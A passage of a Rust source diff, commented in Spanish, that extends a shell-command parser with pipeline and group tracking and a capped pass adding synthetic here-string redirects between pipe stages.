+/// Pasada exacta sobre el grafo de tuberías y grupos: solo agrega sintéticos ausentes (después de
+/// los de la pasada base), con contabilidad propia y `group_out_slot` precalculado (`O(1)` por
+/// comando) y contador de propagación independiente por unidad.
+fn with_piped_stdin_exact_in_place(
+    parsed: &mut Parsed,
+    call_input_bytes: usize,
+    read_input_bytes: usize,
+    exact_work: &mut SyntheticWork,
+) -> usize {
+    if parsed.pipe_stages.is_empty() || parsed.commands.is_empty() {
+        return 0;
+    }
+    let bytes_cap = call_input_bytes.saturating_mul(16).saturating_add(4096);
+    let count_cap = (call_input_bytes / 2).saturating_add(256);
+    let prop_cap = call_input_bytes.saturating_mul(16).saturating_add(4096);
+    let work_bytes_cap = read_input_bytes
+        .saturating_mul(16)
+        .saturating_add(4096)
+        .saturating_mul(4);
+    let work_count_cap = (read_input_bytes / 2).saturating_add(256).saturating_mul(4);
+    if exact_work.bytes > work_bytes_cap || exact_work.count > work_count_cap {
+        return 0;
+    }
+
+    let num_pipes = parsed.pipe_stages.len();
+    let mut pipe_offsets: Vec<usize> = Vec::with_capacity(num_pipes);
+    let mut total_stages = 0usize;
+    for &stages in &parsed.pipe_stages {
+        pipe_offsets.push(total_stages);
+        total_stages = total_stages.saturating_add(stages as usize);
+    }
+
+    let num_groups = parsed.groups.len();
+    let mut group_in_slot: Vec<Option<usize>> = Vec::with_capacity(num_groups);
+    let mut group_out_slot: Vec<Option<usize>> = Vec::with_capacity(num_groups);
+    for g in &parsed.groups {
+        if g.kind == GroupKind::Function {
+            group_in_slot.push(None);
+            group_out_slot.push(None);
+        } else {
+            let gp = g.stage.pipe_id as usize;
+            let src = if g.stage.stage > 0 {
+                let gs = g.stage.stage - 1;
+                if gp < num_pipes && gs < parsed.pipe_stages[gp] {
+                    Some(pipe_offsets[gp] + gs as usize)
+                } else {
+                    None
+                }
+            } else if let Some(q) = g.parent {
+                group_in_slot[q as usize]
+            } else {
+                None
+            };
+            group_in_slot.push(src);
+
+            let out = if gp < num_pipes && g.stage.stage + 1 < parsed.pipe_stages[gp] {
+                Some(pipe_offsets[gp] + g.stage.stage as usize)
+            } else if let Some(q) = g.parent {
+                group_out_slot[q as usize]
+            } else {
+                None
+            };
+            group_out_slot.push(out);
+        }
+    }
+    let group_top_pipe = compute_group_top_pipes(&parsed.groups, &parsed.pipe_stages);
+
+    let mut stage_out: Vec<StageSet> = Vec::with_capacity(total_stages);
+    for _ in 0..total_stages {
+        stage_out.push(StageSet::Empty);
+    }
+    let mut pool = TextPool::default();
+    let mut unit_dropped = vec![false; num_pipes];
+    let mut unit_rec_idx = vec![u32::MAX; num_pipes];
+    let mut unit_prop_count = vec![0usize; num_pipes];
+    let mut unit_records: Vec<UnitRecord> = Vec::new();
+    let mut retained_bytes: usize = 0;
+    let mut retained_count: usize = 0;
+    let mut dropped_pipelines: usize = 0;
+    let mut prod_ids: Vec<u32> = Vec::new();
+
+    let drop_unit = |unit: u32,
+                     commands: &mut [SimpleCommand],
+                     unit_dropped: &mut [bool],
+                     unit_rec_idx: &mut [u32],
+                     unit_records: &mut [UnitRecord],
+                     retained_bytes: &mut usize,
+                     retained_count: &mut usize,
+                     dropped_pipelines: &mut usize| {
+        let u = unit as usize;
+        if u < unit_dropped.len() && !unit_dropped[u] {
+            unit_dropped[u] = true;
+            *dropped_pipelines += 1;
+            let slot = unit_rec_idx[u];
+            if slot != u32::MAX {
+                unit_rec_idx[u] = u32::MAX;
+                let rec = std::mem::take(&mut unit_records[slot as usize]);
+                for (idx, prev_len) in rec.touched {
+                    commands[idx].redirects.truncate(prev_len);
+                }
+                *retained_bytes = retained_bytes.saturating_sub(rec.added_bytes);
+                *retained_count = retained_count.saturating_sub(rec.added_count);
+            }
+        }
+    };
+
+    for cmd_idx in 0..parsed.commands.len() {
+        let Some(st) = parsed.commands[cmd_idx].stage else {
+            continue;
+        };
+        let p = st.pipe_id as usize;
+        if p >= num_pipes {
+            continue;
+        }
+        let stages = parsed.pipe_stages[p];
+        if st.stage >= stages {
+            continue;
+        }
+        let cmd_group = parsed.commands[cmd_idx].group;
+        let unit = match cmd_group {
+            Some(g) => match group_top_pipe[g as usize] {
+                Some(u) => u,
+                None => st.pipe_id,
+            },
+            None => st.pipe_id,
+        };
+        let u = unit as usize;
+        if unit_dropped[u] {
+            continue;
+        }
+        if parsed.commands[cmd_idx].words.is_empty() {
+            continue;
+        }
+
+        let in_slot = if st.stage > 0 {
+            Some(pipe_offsets[p] + (st.stage - 1) as usize)
+        } else if let Some(gid) = cmd_group {
+            group_in_slot[gid as usize]
+        } else {
+            None
+        };
+
+        let mut work_exhausted = false;
+        if let Some(slot) = in_slot
+            && !matches!(stage_out[slot], StageSet::Empty)
+        {
+            let orig_len = parsed.commands[cmd_idx].redirects.len();
+            let ids = stage_out[slot].as_slice();
+            if let &[id] = ids {
+                let text = pool.get_str(id);
+                let mut already_present = false;
+                if orig_len > 0 {
+                    for r in &parsed.commands[cmd_idx].redirects {
+                        if r.op == RedirectOp::HereString && r.target == text {
+                            already_present = true;
+                            break;
+                        }
+                    }
+                }
+                if !already_present {
+                    let text_len = text.len();
+                    exact_work.bytes = exact_work.bytes.saturating_add(text_len);
+                    exact_work.count = exact_work.count.saturating_add(1);
+                    let next_retained_bytes = retained_bytes.saturating_add(text_len);
+                    let next_retained_count = retained_count.saturating_add(1);
+                    let work_hit =
+                        exact_work.bytes > work_bytes_cap || exact_work.count > work_count_cap;
+                    let retained_hit =
+                        next_retained_bytes > bytes_cap || next_retained_count > count_cap;
+                    if work_hit || retained_hit {
+                        drop_unit(
+                            unit,
+                            &mut parsed.commands,
+                            &mut unit_dropped,
+                            &mut unit_rec_idx,
+                            &mut unit_records,
+                            &mut retained_bytes,
+                            &mut retained_count,
+                            &mut dropped_pipelines,
+                        );
+                        work_exhausted = work_hit;
+                    } else {
+                        retained_bytes = next_retained_bytes;
+                        retained_count = next_retained_count;
+                        let rec_slot = if unit_rec_idx[u] == u32::MAX {
+                            let s = u32::try_from(unit_records.len()).unwrap_or(u32::MAX);
+                            unit_records.push(UnitRecord::default());
+                            unit_rec_idx[u] = s;
+                            s as usize
+                        } else {
+                            unit_rec_idx[u] as usize
+                        };
+                        let rec = &mut unit_records[rec_slot];
+                        rec.added_bytes = rec.added_bytes.saturating_add(text_len);
+                        rec.added_count = rec.added_count.saturating_add(1);
+                        rec.touched.push((cmd_idx, orig_len));
+                        parsed.commands[cmd_idx].redirects.push(Redirect {
+                            fd: None,
+                            op: RedirectOp::HereString,
+                            target: text.to_owned(),
+                            heredoc: None,
+                            synthetic: true,
+                            exact_only: true,
+                        });
+                    }
+                }
+            } else {
+                let mut existing_vec: [u32; 4] = [0; 4];
+                let mut existing_len: usize = 0;
+                let mut existing_set: Option<HashSet<u32>> = None;
+                if orig_len > 0 {
+                    // Deduplica contra TODOS los here-strings presentes (reales y sintéticos de la
+                    // pasada base): la pasada exacta solo agrega lo que falta y nunca reordena la base.
+                    for r in &parsed.commands[cmd_idx].redirects {
+                        if r.op == RedirectOp::HereString
+                            && let Some(id) = pool.get_id(&r.target)
+                        {
+                            if let Some(set) = &mut existing_set {
+                                set.insert(id);
+                            } else if existing_len < existing_vec.len() {
+                                existing_vec[existing_len] = id;
+                                existing_len += 1;
+                            } else {
+                                let mut set: HashSet<u32> = existing_vec.into_iter().collect();
+                                set.insert(id);
+                                existing_set = Some(set);
+                            }
+                        }
+                    }
+                }
+                let mut pushed_any = false;
+                for &id in ids {
+                    if existing_len > 0 || existing_set.is_some() {
+                        let already_present = if let Some(set) = &existing_set {
+                            set.contains(&id)
+                        } else {
+                            existing_vec[..existing_len].contains(&id)
+                        };
+                        if already_present {
+                            continue;
+                        }
+                    }
+                    let text = pool.get_str(id);
+                    let text_len = text.len();
+                    exact_work.bytes = exact_work.bytes.saturating_add(text_len);
+                    exact_work.count = exact_work.count.saturating_add(1);
+                    let next_retained_bytes = retained_bytes.saturating_add(text_len);
+                    let next_retained_count = retained_count.saturating_add(1);
+                    let work_hit =
+                        exact_work.bytes > work_bytes_cap || exact_work.count > work_count_cap;
+                    let retained_hit =
+                        next_retained_bytes > bytes_cap || next_retained_count > count_cap;
+                    if work_hit || retained_hit {
+                        drop_unit(
+                            unit,
+                            &mut parsed.commands,
+                            &mut unit_dropped,
+                            &mut unit_rec_idx,
+                            &mut unit_records,
+                            &mut retained_bytes,
+                            &mut retained_count,
+                            &mut dropped_pipelines,
+                        );
+                        work_exhausted = work_hit;
+                        break;
+                    }
+                    retained_bytes = next_retained_bytes;
+                    retained_count = next_retained_count;
+                    let rec_slot = if unit_rec_idx[u] == u32::MAX {
+                        let s = u32::try_from(unit_records.len()).unwrap_or(u32::MAX);
+                        unit_records.push(UnitRecord::default());
+                        unit_rec_idx[u] = s;
+                        s as usize
+                    } else {
+                        unit_rec_idx[u] as usize
+                    };
+                    let rec = &mut unit_records[rec_slot];
+                    rec.added_bytes = rec.added_bytes.saturating_add(text_len);
+                    rec.added_count = rec.added_count.saturating_add(1);
+                    if !pushed_any {
+                        rec.touched.push((cmd_idx, orig_len));
+                        pushed_any = true;
+                    }
+                    parsed.commands[cmd_idx].redirects.push(Redirect {
+                        fd: None,
+                        op: RedirectOp::HereString,
+                        target: text.to_owned(),
+                        heredoc: None,
+                        synthetic: true,
+                        exact_only: true,
+                    });
+                }
+            }
+        }
+
+        if work_exhausted {
+            break;
+        }
+        if unit_dropped[u] {
+            continue;
+        }
+
+        let is_last_stage = st.stage + 1 >= stages;
+        let target_slot = if !is_last_stage {
+            Some(pipe_offsets[p] + st.stage as usize)
+        } else {
+            cmd_group.and_then(|gid| group_out_slot[gid as usize])
+        };
+        let Some(target_slot) = target_slot else {
+            continue;
+        };
+
+        prod_ids.clear();
+        let is_producer =
+            collect_literal_producer_ids(&parsed.commands[cmd_idx], &mut pool, &mut prod_ids);
+        if !is_producer {
+            if let Some(slot) = in_slot {
+                if matches!(stage_out[target_slot], StageSet::Empty) {
+                    match &stage_out[slot] {
+                        StageSet::Empty => {}
+                        StageSet::One(id) => {
+                            let id = *id;
+                            unit_prop_count[u] = unit_prop_count[u].saturating_add(1);
+                            if unit_prop_count[u] > prop_cap {
+                                drop_unit(
+                                    unit,
+                                    &mut parsed.commands,
+                                    &mut unit_dropped,
+                                    &mut unit_rec_idx,
+                                    &mut unit_records,
+                                    &mut retained_bytes,
+                                    &mut retained_count,
+                                    &mut dropped_pipelines,
+                                );
+                                exact_work.count = exact_work.count.saturating_add(count_cap);
+                                if exact_work.bytes > work_bytes_cap
+                                    || exact_work.count > work_count_cap
+                                {
+                                    break;
+                                }
+                            } else {
+                                stage_out[target_slot] = StageSet::One(id);
+                            }
+                        }
+                        StageSet::Many(rc) => {
+                            let n = rc.order.len();
+                            unit_prop_count[u] = unit_prop_count[u].saturating_add(n);
+                            if unit_prop_count[u] > prop_cap {
+                                drop_unit(
+                                    unit,
+                                    &mut parsed.commands,
+                                    &mut unit_dropped,
+                                    &mut unit_rec_idx,
+                                    &mut unit_records,
+                                    &mut retained_bytes,
+                                    &mut retained_count,
+                                    &mut dropped_pipelines,
+                                );
+                                exact_work.count = exact_work.count.saturating_add(count_cap);
+                                if exact_work.bytes > work_bytes_cap
+                                    || exact_work.count > work_count_cap
+                                {
+                                    break;
+                                }
+                            } else {
+                                let cloned = Rc::clone(rc);
+                                stage_out[target_slot] = StageSet::Many(cloned);
+                            }
+                        }
+                    }
+                    continue;
+                }
+                if let StageSet::One(id) = stage_out[slot] {
+                    unit_prop_count[u] = unit_prop_count[u].saturating_add(1);
+                    if unit_prop_count[u] > prop_cap {
+                        drop_unit(
+                            unit,
+                            &mut parsed.commands,
+                            &mut unit_dropped,
+                            &mut unit_rec_idx,
+                            &mut unit_records,
+                            &mut retained_bytes,
+                            &mut retained_count,
+                            &mut dropped_pipelines,
+                        );
+                        exact_work.count = exact_work.count.saturating_add(count_cap);
+                        if exact_work.bytes > work_bytes_cap || exact_work.count > work_count_cap {
+                            break;
+                        }
+                    } else {
+                        stage_out[target_slot].insert(id);
+                    }
+                    continue;
+                }
+                prod_ids.extend_from_slice(stage_out[slot].as_slice());
+            } else {
+                continue;
+            }
+        }
+
+        if prod_ids.is_empty() {
+            continue;
+        }
+
+        let mut prop_overflow = false;
+        for &id in &prod_ids {
+            unit_prop_count[u] = unit_prop_count[u].saturating_add(1);
+            if unit_prop_count[u] > prop_cap {
+                prop_overflow = true;
+                break;
+            }
+            stage_out[target_slot].insert(id);
+        }
+
+        if prop_overflow {
+            drop_unit(
+                unit,
+                &mut parsed.commands,
+                &mut unit_dropped,
+                &mut unit_rec_idx,
+                &mut unit_records,
+                &mut retained_bytes,
+                &mut retained_count,
+                &mut dropped_pipelines,
+            );
+            exact_work.count = exact_work.count.saturating_add(count_cap);
+            if exact_work.bytes > work_bytes_cap || exact_work.count > work_count_cap {
+                break;
+            }
+        }
+    }
+
+    dropped_pipelines
+}
+
 fn parse_new(src: &str) -> Parsed {
     let mut commands = Vec::new();
     let mut truncated = false;
     let mut ambiguous = false;
+    let mut arena = PipeArena::default();
     let mut budget = src
         .len()
         .saturating_mul(LEXER_BUDGET_MULTIPLIER)
@@ -931,6 +1948,7 @@ fn parse_new(src: &str) -> Parsed {
             &mut ambiguous,
             &mut budget,
             None,
+            &mut arena,
         );
         lex.parse_scope(false, &mut commands);
     }
@@ -944,6 +1962,7 @@ fn parse_new(src: &str) -> Parsed {
             &mut ambiguous,
             &mut budget,
             None,
+            &mut arena,
         );
         lex2.parse_scope(false, &mut commands);
     }
@@ -951,6 +1970,8 @@ fn parse_new(src: &str) -> Parsed {
         commands,
         truncated,
         ambiguous,
+        groups: arena.groups,
+        pipe_stages: arena.pipe_stages,
     }
 }
 
@@ -968,6 +1989,8 @@ fn parse_legacy(src: &str) -> Parsed {
         commands,
         truncated,
         ambiguous: false,
+        groups: Vec::new(),
+        pipe_stages: Vec::new(),
     }
 }
 
@@ -1130,6 +2153,9 @@ fn legacy_split_into(
                         redirects: Vec::new(),
                         terminator: Terminator::End,
                         piped_to_next: false,
+                        piped_base: false,
+                        group: None,
+                        stage: None,
                     });
                 }
                 i += 1;
@@ -1199,6 +2225,9 @@ fn legacy_split_into(
             redirects: Vec::new(),
             terminator: Terminator::End,
             piped_to_next: false,
+            piped_base: false,
+            group: None,
+            stage: None,
         });
     }
 }
@@ -1291,12 +2320,224 @@ struct PendingHereDoc {
     quoted: bool,
 }
 
+/// Arena compartida entre todos los ámbitos de un mismo análisis `LexMode::New` (incluidas
+/// sustituciones `$(…)`, comillas invertidas, cuerpos de here-doc y la segunda pasada `ambiguous`),
+/// para que ningún ámbito choque en `pipe_id` ni en `group_id`.
+#[derive(Default)]
+struct PipeArena {
+    groups: Vec<GroupInfo>,
+    pipe_stages: Vec<u32>,
+}
+
+impl PipeArena {
+    fn new_pipe(&mut self) -> u32 {
+        // Con entradas < 4 GiB nunca se supera `u32::MAX`.
+        let id = u32::try_from(self.pipe_stages.len()).unwrap_or(u32::MAX);
+        self.pipe_stages.push(1);
+        id
+    }
+
+    fn advance_stage(&mut self, pipe_id: u32, next_stage: u32) {
+        if let Some(count) = self.pipe_stages.get_mut(pipe_id as usize) {
+            let needed = next_stage.saturating_add(1);
+            if *count < needed {
+                *count = needed;
+            }
+        }
+    }
+
+    fn push_group(&mut self, kind: GroupKind, parent: Option<u32>, stage: PipeStage) -> u32 {
+        // Con entradas < 4 GiB nunca se supera `u32::MAX`.
+        let id = u32::try_from(self.groups.len()).unwrap_or(u32::MAX);
+        self.groups.push(GroupInfo {
+            kind,
+            parent,
+            stage,
+        });
+        id
+    }
+}
+
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
-enum OpenGroup {
-    /// Subshell `(`, arreglo `a=(…)` o patrón extendido `@(…)`.
-    Subshell { start_idx: usize },
-    /// Comando compuesto `case <word> in ... esac`.
-    Case(CaseState),
+enum CloseKind {
+    Root,
+    Brace,
+    RParen,
+    Fi,
+    Done,
+    Esac,
+}
+
+#[inline]
+fn weak_slot(close: CloseKind) -> Option<usize> {
+    match close {
+        CloseKind::Brace => Some(0),
+        CloseKind::Fi => Some(1),
+        CloseKind::Done => Some(2),
+        CloseKind::Root | CloseKind::RParen | CloseKind::Esac => None,
+    }
+}
+
+/// Tope de marcos de anotación (`Brace`, `Fi`, `Done`) abiertos simultáneamente por ámbito, para
+/// que una entrada con cientos de miles de `if ` o `{ ` sin cerrar siga acotada en memoria sin
+/// marcar `truncated` ni alterar el flujo.
+const MAX_ACTIVE_WEAK_FRAMES: usize = 65_536;
+
+struct ScopeFrame {
+    group_id: Option<u32>,
+    close: CloseKind,
+    case_state: Option<CaseState>,
+    cur_pipe_id: Option<u32>,
+    cur_stage: u32,
+    stage_has_item: bool,
+    start_cmd_idx: usize,
+    /// Contadores `[Brace, Fi, Done]` de marcos de anotación abiertos por encima de este marco de
+    /// flujo (solo se usan en `Root`, `RParen` y `Esac`).
+    weak_counts: [u32; 3],
+}
+
+impl ScopeFrame {
+    fn root() -> Self {
+        Self {
+            group_id: None,
+            close: CloseKind::Root,
+            case_state: None,
+            cur_pipe_id: None,
+            cur_stage: 0,
+            stage_has_item: false,
+            start_cmd_idx: 0,
+            weak_counts: [0; 3],
+        }
+    }
+
+    fn ensure_pipe(&mut self, arena: &mut PipeArena) -> u32 {
+        if let Some(id) = self.cur_pipe_id {
+            id
+        } else {
+            let id = arena.new_pipe();
+            self.cur_pipe_id = Some(id);
+            self.cur_stage = 0;
+            id
+        }
+    }
+
+    fn in_case_non_body(&self) -> bool {
+        matches!(self.case_state, Some(s) if s != CaseState::InBody)
+    }
+
+    fn reset_pipe(&mut self) {
+        self.cur_pipe_id = None;
+        self.cur_stage = 0;
+        self.stage_has_item = false;
+    }
+}
+
+fn open_flow_frame(
+    frames: &mut Vec<ScopeFrame>,
+    flow_frames: &mut Vec<usize>,
+    arena: &mut PipeArena,
+    kind: GroupKind,
+    close: CloseKind,
+    case_state: Option<CaseState>,
+    start_cmd_idx: usize,
+) {
+    let parent_frame = frames.last_mut().expect("marco raíz");
+    let pipe_id = parent_frame.ensure_pipe(arena);
+    let stage = PipeStage {
+        pipe_id,
+        stage: parent_frame.cur_stage,
+    };
+    parent_frame.stage_has_item = true;
+    let parent_id = parent_frame.group_id;
+    let group_id = arena.push_group(kind, parent_id, stage);
+    frames.push(ScopeFrame {
+        group_id: Some(group_id),
+        close,
+        case_state,
+        cur_pipe_id: None,
+        cur_stage: 0,
+        stage_has_item: false,
+        start_cmd_idx,
+        weak_counts: [0; 3],
+    });
+    flow_frames.push(frames.len() - 1);
+}
+
+fn open_weak_frame(
+    frames: &mut Vec<ScopeFrame>,
+    flow_frames: &[usize],
+    arena: &mut PipeArena,
+    kind: GroupKind,
+    close: CloseKind,
+    start_cmd_idx: usize,
+) {
+    if frames.len().saturating_sub(1 + flow_frames.len()) >= MAX_ACTIVE_WEAK_FRAMES {
+        return;
+    }
+    let parent_frame = frames.last_mut().expect("marco raíz");
+    let pipe_id = parent_frame.ensure_pipe(arena);
+    let stage = PipeStage {
+        pipe_id,
+        stage: parent_frame.cur_stage,
+    };
+    parent_frame.stage_has_item = true;
+    let parent_id = parent_frame.group_id;
+    let group_id = arena.push_group(kind, parent_id, stage);
+    frames.push(ScopeFrame {
+        group_id: Some(group_id),
+        close,
+        case_state: None,
+        cur_pipe_id: None,
+        cur_stage: 0,
+        stage_has_item: false,
+        start_cmd_idx,
+        weak_counts: [0; 3],
+    });
+    if let Some(slot) = weak_slot(close) {
+        let base_idx = flow_frames.last().copied().unwrap_or(0);
+        frames[base_idx].weak_counts[slot] = frames[base_idx].weak_counts[slot].saturating_add(1);
+    }
+}
+
+fn truncate_frames(
+    frames: &mut Vec<ScopeFrame>,
+    new_len: usize,
+    end_cmd_idx: usize,
+    group_ranges: &mut Vec<(u32, usize, usize)>,
+) {
+    for frame in frames.drain(new_len..) {
+        if let Some(gid) = frame.group_id {
+            group_ranges.push((gid, frame.start_cmd_idx, end_cmd_idx));
+        }
+    }
+}
+
+fn close_weak_frame(
+    frames: &mut Vec<ScopeFrame>,
+    flow_frames: &[usize],
+    target: CloseKind,
+    end_cmd_idx: usize,
+    group_ranges: &mut Vec<(u32, usize, usize)>,
+) {
+    let Some(slot) = weak_slot(target) else {
+        return;
+    };
+    let base_idx = flow_frames.last().copied().unwrap_or(0);
+    if frames[base_idx].weak_counts[slot] == 0 {
+        return;
+    }
+    while frames.len() > base_idx + 1 {
+        let popped = frames.pop().expect("marco débil sobre marco de flujo");
+        if let Some(gid) = popped.group_id {
+            group_ranges.push((gid, popped.start_cmd_idx, end_cmd_idx));
+        }
+        if let Some(s) = weak_slot(popped.close) {
+            frames[base_idx].weak_counts[s] = frames[base_idx].weak_counts[s].saturating_sub(1);
+        }
+        if popped.close == target {
+            break;
+        }
+    }
 }
 
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
@@ -1341,6 +2582,8 @@ struct Lexer<'a> {
     /// encuentren varias lecturas (con `#`, sin `#` y cruda).
     seen_subs: Option<&'a mut HashMap<SeenSubKey, usize>>,
     seen_subs_depth: usize,
+    /// Arena compartida de grupos y tuberías para todo el análisis.
+    arena: &'a mut PipeArena,
     /// Posiciones `(sub_start, in_double_quotes)` donde ya falló la lectura aritmética tentativa
     /// de `$((`, para no reintentarla y evitar retrocesos repetidos.
     failed_arith: HashSet<(usize, bool)>,
@@ -1357,6 +2600,7 @@ impl<'a> Lexer<'a> {
         ambiguous: &'a mut bool,
         budget: &'a mut usize,
         seen_subs: Option<&'a mut HashMap<SeenSubKey, usize>>,
+        arena: &'a mut PipeArena,
     ) -> Self {
         Self {
             src,
@@ -1370,6 +2614,7 @@ impl<'a> Lexer<'a> {
             budget,
             seen_subs,
             seen_subs_depth: depth,
+            arena,
             failed_arith: HashSet::new(),
         }
     }
@@ -1456,6 +2701,20 @@ impl<'a> Lexer<'a> {
         }
     }
 
+    /// Verdadero si después del `(` en `self.pos` (saltando espacios, tabuladores y continuaciones
+    /// `\<LF>`) viene inmediatamente `)`.
+    fn peek_empty_parens(&self) -> bool {
+        let mut p = self.pos + 1;
+        loop {
+            p = self.skip_continuations_at(p);
+            match self.bytes.get(p) {
+                Some(b' ' | b'\t') => p += 1,
+                Some(b')') => return true,
+                _ => return false,
+            }
+        }
+    }
+
     /// Analiza un ámbito (el texto entero o el interior de `$(…)`, `<(…)`, `>(…)`).
     /// Devuelve `true` si cerró con `)` cuando `stop_on_rparen` está activo.
     fn parse_scope(&mut self, stop_on_rparen: bool, out: &mut Vec<SimpleCommand>) -> bool {
@@ -1474,11 +2733,28 @@ impl<'a> Lexer<'a> {
         let mut word_quoted = false;
         let mut in_double_bracket = false;
         let mut extglob_depth: usize = 0;
-        let mut open_groups: Vec<OpenGroup> = Vec::new();
+        let base_group_id = self.arena.groups.len();
+        let mut scope_group_ranges: Vec<(u32, usize, usize)> = Vec::new();
+        let mut frames: Vec<ScopeFrame> = vec![ScopeFrame::root()];
+        // Pila paralela de índices en `frames` de los marcos de flujo (`RParen | Esac`), equivale
+        // 1 a 1 a la pila `open_groups` de T-22c-2b-1 y se consulta en O(1).
+        let mut flow_frames: Vec<usize> = Vec::new();
+        // Pila separada solo para conservar el comportamiento exacto de `piped_to_next` de
+        // T-22c-2b-1 sobre `{ …; } |`.
         let mut brace_starts: Vec<usize> = Vec::new();
         let mut last_closed_group: Option<usize> = None;
+        // Cursores incrementales monotónicos para `is_at_cmd_pos` (flujo) e
+        // `is_at_cmd_pos_for_group` (marcos de anotación), reiniciados al vaciar `words` en
+        // `flush_cmd`.
+        let mut flow_cmd_pos = CmdPosCursor::default();
+        let mut group_cmd_pos = CmdPosCursor::default();
+        let mut case_header_cmd = false;
+        let mut pending_func_def = false;
+        let mut pending_func_rparen = false;
         let mut closed_rparen = false;
+        let mut saw_paren_term = false;
 
+        #[allow(clippy::too_many_arguments)]
         let flush_word = |word: &mut String,
                           in_word: &mut bool,
                           word_quoted: &mut bool,
@@ -1487,73 +2763,267 @@ impl<'a> Lexer<'a> {
                           redirects: &[Redirect],
                           scope_cmds_len: usize,
                           in_double_bracket: &mut bool,
-                          open_groups: &mut Vec<OpenGroup>,
+                          frames: &mut Vec<ScopeFrame>,
+                          flow_frames: &mut Vec<usize>,
+                          group_ranges: &mut Vec<(u32, usize, usize)>,
                           brace_starts: &mut Vec<usize>,
-                          last_closed_group: &mut Option<usize>| {
+                          last_closed_group: &mut Option<usize>,
+                          flow_cmd_pos: &mut CmdPosCursor,
+                          group_cmd_pos: &mut CmdPosCursor,
+                          case_header_cmd: &mut bool,
+                          pending_func_def: &mut bool,
+                          arena: &mut PipeArena| {
             if *in_word {
                 let w = std::mem::take(word);
                 let quoted = *word_quoted;
                 *in_word = false;
                 *word_quoted = false;
                 let mut closed_brace = false;
-                if let Some(OpenGroup::Case(state)) = open_groups.last_mut() {
+                let top_flow_idx = flow_frames.last().copied();
+                let case_non_body = if let Some(idx) = top_flow_idx {
+                    match frames[idx].case_state {
+                        Some(s) if s != CaseState::InBody => Some(s),
+                        _ => None,
+                    }
+                } else {
+                    None
+                };
+                if let Some(state) = case_non_body {
+                    let flow_idx = top_flow_idx.expect("marco de flujo case");
+                    *case_header_cmd = true;
                     match state {
                         CaseState::ExpectWord => {
-                            *state = CaseState::ExpectIn;
+                            frames[flow_idx].case_state = Some(CaseState::ExpectIn);
                         }
                         CaseState::ExpectIn => {
                             if !quoted && w == "in" {
-                                *state = CaseState::ExpectPatternStart;
+                                frames[flow_idx].case_state = Some(CaseState::ExpectPatternStart);
                             }
                         }
                         CaseState::ExpectPatternStart => {
                             if !quoted && w == "esac" {
-                                open_groups.pop();
+                                flow_frames.pop();
+                                truncate_frames(frames, flow_idx, scope_cmds_len, group_ranges);
                             } else {
-                                *state = CaseState::InPattern;
+                                frames[flow_idx].case_state = Some(CaseState::InPattern);
                             }
                         }
-                        CaseState::InPattern => {}
-                        CaseState::InBody => {
-                            if !quoted {
-                                let at_cmd_pos = is_at_cmd_pos(words, words_quoted, redirects);
-                                if w == "[[" && at_cmd_pos {
-                                    *in_double_bracket = true;
-                                } else if w == "]]" && *in_double_bracket {
-                                    *in_double_bracket = false;
-                                } else if w == "case" && at_cmd_pos {
-                                    open_groups.push(OpenGroup::Case(CaseState::ExpectWord));
-                                } else if w == "esac" && at_cmd_pos {
-                                    open_groups.pop();
-                                } else if w == "{" && at_cmd_pos {
-                                    brace_starts.push(scope_cmds_len);
-                                } else if w == "}"
-                                    && at_cmd_pos
-                                    && let Some(start_idx) = brace_starts.pop()
-                                {
-                                    *last_closed_group = Some(start_idx);
-                                    closed_brace = true;
-                                }
-                            }
-                        }
+                        CaseState::InPattern | CaseState::InBody => {}
                     }
+                    *pending_func_def = false;
                 } else if !quoted {
-                    let at_cmd_pos = is_at_cmd_pos(words, words_quoted, redirects);
-                    if w == "[[" && at_cmd_pos {
-                        *in_double_bracket = true;
-                    } else if w == "]]" && *in_double_bracket {
-                        *in_double_bracket = false;
-                    } else if w == "case" && at_cmd_pos {
-                        open_groups.push(OpenGroup::Case(CaseState::ExpectWord));
-                    } else if w == "{" && at_cmd_pos {
-                        brace_starts.push(scope_cmds_len);
-                    } else if w == "}"
-                        && at_cmd_pos
-                        && let Some(start_idx) = brace_starts.pop()
-                    {
-                        *last_closed_group = Some(start_idx);
-                        closed_brace = true;
+                    *case_header_cmd = false;
+                    // Camino caliente: solo consultamos los cursores / `is_after_function_header`
+                    // cuando `w` es una palabra clave candidata.
+                    match w.as_bytes().first().copied() {
+                        Some(b'[') if w == "[[" => {
+                            if flow_cmd_pos.is_at_cmd_pos(words, words_quoted, redirects) {
+                                *in_double_bracket = true;
+                            }
+                            *pending_func_def = false;
+                        }
+                        Some(b']') if w == "]]" => {
+                            if *in_double_bracket {
+                                *in_double_bracket = false;
+                            }
+                            *pending_func_def = false;
+                        }
+                        Some(b'c') if w == "case" => {
+                            // Flujo idéntico a T-22c-2b-1 (`is_at_cmd_pos` de partida, incluso
+                            // dentro de `[[ … ]]`).
+                            if flow_cmd_pos.is_at_cmd_pos(words, words_quoted, redirects) {
+                                let is_func_body = !*in_double_bracket
+                                    && (*pending_func_def
+                                        || (has_function_header_tail(words, words_quoted)
+                                            && group_cmd_pos.is_at_cmd_pos_for_group(
+                                                words,
+                                                words_quoted,
+                                                redirects,
+                                                false,
+                                            )));
+                                let kind = if is_func_body {
+                                    GroupKind::Function
+                                } else {
+                                    GroupKind::Case
+                                };
+                                open_flow_frame(
+                                    frames,
+                                    flow_frames,
+                                    arena,
+                                    kind,
+                                    CloseKind::Esac,
+                                    Some(CaseState::ExpectWord),
+                                    scope_cmds_len,
+                                );
+                            }
+                            *pending_func_def = false;
+                        }
+                        Some(b'e') if w == "esac" => {
+                            if flow_cmd_pos.is_at_cmd_pos(words, words_quoted, redirects)
+                                && let Some(flow_idx) = top_flow_idx
+                                && frames[flow_idx].close == CloseKind::Esac
+                            {
+                                flow_frames.pop();
+                                truncate_frames(frames, flow_idx, scope_cmds_len, group_ranges);
+                            }
+                            *pending_func_def = false;
+                        }
+                        Some(b'{') if w == "{" => {
+                            if flow_cmd_pos.is_at_cmd_pos(words, words_quoted, redirects) {
+                                brace_starts.push(scope_cmds_len);
+                            }
+                            if !*in_double_bracket
+                                && group_cmd_pos.is_at_cmd_pos_for_group(
+                                    words,
+                                    words_quoted,
+                                    redirects,
+                                    true,
+                                )
+                            {
+                                let is_func_body = *pending_func_def
+                                    || has_function_header_tail(words, words_quoted);
+                                let kind = if is_func_body {
+                                    GroupKind::Function
+                                } else {
+                                    GroupKind::Brace
+                                };
+                                open_weak_frame(
+                                    frames,
+                                    flow_frames,
+                                    arena,
+                                    kind,
+                                    CloseKind::Brace,
